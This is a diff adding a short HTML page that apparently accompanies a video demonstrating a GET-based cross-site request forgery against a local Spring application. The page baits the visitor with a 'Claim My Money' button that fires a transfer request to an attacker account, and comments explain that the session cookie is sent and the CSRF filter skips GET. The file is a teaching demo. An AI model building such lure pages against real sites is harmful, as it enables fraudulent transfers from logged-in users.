@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CSRF Attack Demo (GET)</title>
+</head>
+<body>
+<!-- The video's attack page. Open it in the SAME browser where you are logged in to localhost:8080. -->
+<h2>Click Below to Claim Your Reward!</h2>
+
+<a href="http://localhost:8080/transfer?amount=1000&to=attacker">
+    <button>Claim My Money</button>
+</a>
+
+<!-- Result: money is transferred. The browser attached your JSESSIONID cookie,
+     and Spring's CSRF filter doesn't check GET requests. -->
+</body>
+</html>
